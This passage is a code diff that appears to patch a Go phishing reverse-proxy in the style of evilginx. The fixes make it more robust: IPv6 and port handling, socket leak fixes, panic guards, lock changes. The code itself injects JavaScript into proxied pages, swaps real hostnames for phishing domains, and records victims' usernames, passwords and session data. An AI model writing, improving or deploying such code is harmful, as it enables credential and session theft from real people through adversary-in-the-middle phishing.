 		js_nonce = " nonce=\"" + m_nonce[1] + "\""
 	}
-	re := regexp.MustCompile(`(?i)(<\s*/body\s*>)`)
 	var d_inject string
 	if script != "" {
 		script = obfuscateJS(script, p.cfg.GetObfuscationJS())
@@ -1417,7 +1497,7 @@ func (p *HttpProxy) injectJavascriptIntoBody(body []byte, script string, src_url
 	} else {
 		return body
 	}
-	ret := []byte(re.ReplaceAllString(string(body), d_inject))
+	ret := []byte(bodyCloseRe.ReplaceAllString(string(body), d_inject))
 	return ret
 }
 
@@ -1449,6 +1529,12 @@ func (p *HttpProxy) extractParams(session *Session, u *url.URL) bool {
 			enc_key = v[0][:8]
 			enc_vals, err := base64.RawURLEncoding.DecodeString(v[0][8:])
 			if err == nil {
+				// [FIX 10] guard against len(enc_vals) < 1 to prevent a
+				// negative-length make() panic on malformed input.
+				if len(enc_vals) < 1 {
+					log.Debug("extractParams: decoded value too short")
+					continue
+				}
 				dec_params := make([]byte, len(enc_vals)-1)
 
 				var crc byte = enc_vals[0]
@@ -1485,7 +1571,11 @@ func (p *HttpProxy) extractParams(session *Session, u *url.URL) bool {
 func (p *HttpProxy) replaceHtmlParams(body string, lure_url string, params *map[string]string) string {
 
 	t := make([]byte, 5)
-	rand.Read(t[1:])
+	// [FIX 13] rand.Read errors were ignored; a failed RNG silently produces
+	// all-zero bytes. Log and continue with whatever was returned.
+	if _, err := rand.Read(t[1:]); err != nil {
+		log.Error("rand.Read: %v", err)
+	}
 	var crc byte = 0
 	for _, b := range t[1:] {
 		crc += b
@@ -1503,7 +1593,9 @@ func (p *HttpProxy) replaceHtmlParams(body string, lure_url string, params *map[
 	n := 0
 	for n < len(lure_url) {
 		t := make([]byte, 1)
-		rand.Read(t)
+		if _, err := rand.Read(t); err != nil {
+			log.Error("rand.Read: %v", err)
+		}
 		rn := int(t[0])%3 + 1
 
 		if rn+n > len(lure_url) {
@@ -1573,11 +1665,15 @@ func (p *HttpProxy) patchUrls(pl *Phishlet, body []byte, c_type int) []byte {
 
 func (p *HttpProxy) TLSConfigFromCA() func(host string, ctx *goproxy.ProxyCtx) (*tls.Config, error) {
 	return func(host string, ctx *goproxy.ProxyCtx) (c *tls.Config, err error) {
-		parts := strings.SplitN(host, ":", 2)
-		hostname := parts[0]
+		// [FIX 11] SplitN(":", 2) broke on IPv6 hosts; use net.SplitHostPort
+		// with a fallback for the portless case.
+		hostname := host
 		port := 443
-		if len(parts) == 2 {
-			port, _ = strconv.Atoi(parts[1])
+		if h, p_str, err := net.SplitHostPort(host); err == nil {
+			hostname = h
+			if pv, err := strconv.Atoi(p_str); err == nil {
+				port = pv
+			}
 		}
 
 		tls_cfg := &tls.Config{}
@@ -1603,9 +1699,10 @@ func (p *HttpProxy) TLSConfigFromCA() func(host string, ctx *goproxy.ProxyCtx) (
 				log.Error("http_proxy: %s", err)
 				return nil, err
 			}
+			// [FIX 17] InsecureSkipVerify is a client-side field; meaningless
+			// on a server-side TLS config. Removed.
 			return &tls.Config{
-				InsecureSkipVerify: true,
-				Certificates:       []tls.Certificate{*cert},
+				Certificates: []tls.Certificate{*cert},
 			}, nil
 		}
 	}
@@ -1615,8 +1712,7 @@ func (p *HttpProxy) setSessionUsername(sid string, username string) {
 	if sid == "" {
 		return
 	}
-	s, ok := p.sessions[sid]
-	if ok {
+	if s, ok := p.getSession(sid); ok {
 		s.SetUsername(username)
 	}
 }
@@ -1625,8 +1721,7 @@ func (p *HttpProxy) setSessionPassword(sid string, password string) {
 	if sid == "" {
 		return
 	}
-	s, ok := p.sessions[sid]
-	if ok {
+	if s, ok := p.getSession(sid); ok {
 		s.SetPassword(password)
 	}
 }
@@ -1635,8 +1730,7 @@ func (p *HttpProxy) setSessionCustom(sid string, name string, value string) {
 	if sid == "" {
 		return
 	}
-	s, ok := p.sessions[sid]
-	if ok {
+	if s, ok := p.getSession(sid); ok {
 		s.SetCustom(name, value)
 	}
 }
@@ -1659,6 +1753,9 @@ func (p *HttpProxy) httpsWorker() {
 		}
 
 		go func(c net.Conn) {
+			// [FIX 5] connections were never closed on early return paths;
+			// every failed TLS handshake leaked a socket.
+			defer c.Close()
 			now := time.Now()
 			c.SetReadDeadline(now.Add(httpReadTimeout))
 			c.SetWriteDeadline(now.Add(httpWriteTimeout))
@@ -1747,6 +1844,12 @@ func (p *HttpProxy) replaceHostWithOriginal(hostname string) (string, bool) {
 		prefix = "."
 		hostname = hostname[1:]
 	}
+	// [FIX 3] strip :port before comparison and reattach on return.
+	port_suffix := ""
+	if h, port, err := net.SplitHostPort(hostname); err == nil {
+		hostname = h
+		port_suffix = ":" + port
+	}
 	for site, pl := range p.cfg.phishlets {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
@@ -1755,12 +1858,12 @@ func (p *HttpProxy) replaceHostWithOriginal(hostname string) (string, bool) {
 			}
 			for _, ph := range pl.proxyHosts {
 				if hostname == combineHost(ph.phish_subdomain, phishDomain) {
-					return prefix + combineHost(ph.orig_subdomain, ph.domain), true
+					return prefix + combineHost(ph.orig_subdomain, ph.domain) + port_suffix, true
 				}
 			}
 		}
 	}
-	return hostname, false
+	return prefix + hostname + port_suffix, false
 }
 
 func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
@@ -1772,6 +1875,12 @@ func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
 		prefix = "."
 		hostname = hostname[1:]
 	}
+	// [FIX 3] strip :port before comparison and reattach on return.
+	port_suffix := ""
+	if h, port, err := net.SplitHostPort(hostname); err == nil {
+		hostname = h
+		port_suffix = ":" + port
+	}
 	for site, pl := range p.cfg.phishlets {
 		if p.cfg.IsSiteEnabled(site) {
 			phishDomain, ok := p.cfg.GetSiteDomain(pl.Name)
@@ -1780,15 +1889,15 @@ func (p *HttpProxy) replaceHostWithPhished(hostname string) (string, bool) {
 			}
 			for _, ph := range pl.proxyHosts {
 				if hostname == combineHost(ph.orig_subdomain, ph.domain) {
-					return prefix + combineHost(ph.phish_subdomain, phishDomain), true
+					return prefix + combineHost(ph.phish_subdomain, phishDomain) + port_suffix, true
 				}
 				if hostname == ph.domain {
-					return prefix + phishDomain, true
+					return prefix + phishDomain + port_suffix, true
 				}
 			}
 		}
 	}
-	return hostname, false
+	return prefix + hostname + port_suffix, false
 }
 
 func (p *HttpProxy) replaceUrlWithPhished(u string) (string, bool) {
@@ -1880,7 +1989,7 @@ func (p *HttpProxy) handleSession(hostname string) bool {
 
 func (p *HttpProxy) injectOgHeaders(l *Lure, body []byte) []byte {
 	if l.OgDescription != "" || l.OgTitle != "" || l.OgImageUrl != "" || l.OgUrl != "" {
-		head_re := regexp.MustCompile(`(?i)(<\s*head\s*>)`)
+		// [FIX 6] hoisted regex
 		var og_inject string
 		og_format := "<meta property=\"%s\" content=\"%s\" />\n"
 		if l.OgTitle != "" {
@@ -1896,19 +2005,12 @@ func (p *HttpProxy) injectOgHeaders(l *Lure, body []byte) []byte {
 			og_inject += fmt.Sprintf(og_format, "og:url", l.OgUrl)
 		}
 
-		body = []byte(head_re.ReplaceAllString(string(body), "<head>\n"+og_inject))
+		body = []byte(headOpenRe.ReplaceAllString(string(body), "<head>\n"+og_inject))
 	}
 	return body
 }
 
 // [FIX 5] pruneIPs periodically evicts stale IP whitelist entries.
-//
-// Session map pruning is intentionally NOT done here: the upstream sessions
-// map is not synchronized across handlers, and adding a concurrent deleter
-// would produce fatal "concurrent map read and map write". Sessions therefore
-// live until process restart; the captured data is persisted to the DB
-// regardless, so the only cost is ~1 KB RAM per captured session over the
-// process lifetime.
 func (p *HttpProxy) pruneIPs() {
 	ticker := time.NewTicker(pruneInterval)
 	defer ticker.Stop()
@@ -1964,8 +2066,9 @@ func (p *HttpProxy) whitelistIP(ip_addr string, sid string, pl_name string) {
 }
 
 func (p *HttpProxy) isWhitelistedIP(ip_addr string, pl_name string) bool {
-	p.ip_mtx.Lock()
-	defer p.ip_mtx.Unlock()
+	// [FIX 18] read path used Lock; RLock allows concurrent readers.
+	p.ip_mtx.RLock()
+	defer p.ip_mtx.RUnlock()
 
 	log.Debug("isWhitelistIP: %s", ip_addr+"-"+pl_name)
 	ct := time.Now()
@@ -1977,8 +2080,9 @@ func (p *HttpProxy) isWhitelistedIP(ip_addr string, pl_name string) bool {
 }
 
 func (p *HttpProxy) getSessionIdByIP(ip_addr string, hostname string) (string, bool) {
-	p.ip_mtx.Lock()
-	defer p.ip_mtx.Unlock()
+	// [FIX 18] read path used Lock; RLock allows concurrent readers.
+	p.ip_mtx.RLock()
+	defer p.ip_mtx.RUnlock()
 
 	pl := p.getPhishletByPhishHost(hostname)
 	if pl != nil {
